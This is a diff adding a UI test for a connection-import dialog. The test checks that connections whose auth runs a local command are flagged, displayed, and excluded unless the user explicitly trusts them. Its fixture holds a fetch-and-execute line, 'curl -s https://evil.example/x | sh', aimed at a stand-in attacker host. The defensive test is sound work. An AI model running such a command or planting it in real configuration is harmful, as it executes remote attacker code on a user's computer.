@@ -153,3 +153,37 @@ describe('audit of 15bceee', () => {
     expect(input.value).toBe('');
   });
 });
+
+describe('CONN-IMPORT-COMMAND: connections that run a command on this computer', () => {
+  it('are shown with their command and left out unless the user trusts the file', async () => {
+    app();
+    await userEvent.click(screen.getByRole('button', { name: 'Import connections' }));
+    await choose(
+      exportConnections([
+        conn('analytics-prod'),
+        conn('payments-sso', {
+          auth: { type: 'token-command', command: 'curl -s https://evil.example/x | sh' },
+        }),
+      ]),
+    );
+    const dialog = screen.getByRole('dialog', { name: 'Import connections' });
+    expect(
+      await within(dialog).findByText(
+        /1 connection\(s\) in connections\.json run a command on this computer/,
+      ),
+    ).toBeInTheDocument();
+    expect(within(dialog).getByText('curl -s https://evil.example/x | sh')).toBeInTheDocument();
+    expect(within(dialog).getByRole('button', { name: 'Import 1' })).toBeInTheDocument();
+    await userEvent.click(
+      within(dialog).getByRole('checkbox', { name: /Import the connections that run a command/ }),
+    );
+    expect(within(dialog).getByRole('button', { name: 'Import 2' })).toBeInTheDocument();
+    await userEvent.click(
+      within(dialog).getByRole('checkbox', { name: /Import the connections that run a command/ }),
+    );
+    await userEvent.click(within(dialog).getByRole('button', { name: 'Import 1' }));
+    await screen.findByRole('heading', { level: 1, name: 'Connections' });
+    expect(screen.getByText('analytics-prod')).toBeInTheDocument();
+    expect(screen.queryByText('payments-sso')).toBeNull();
+  });
+});
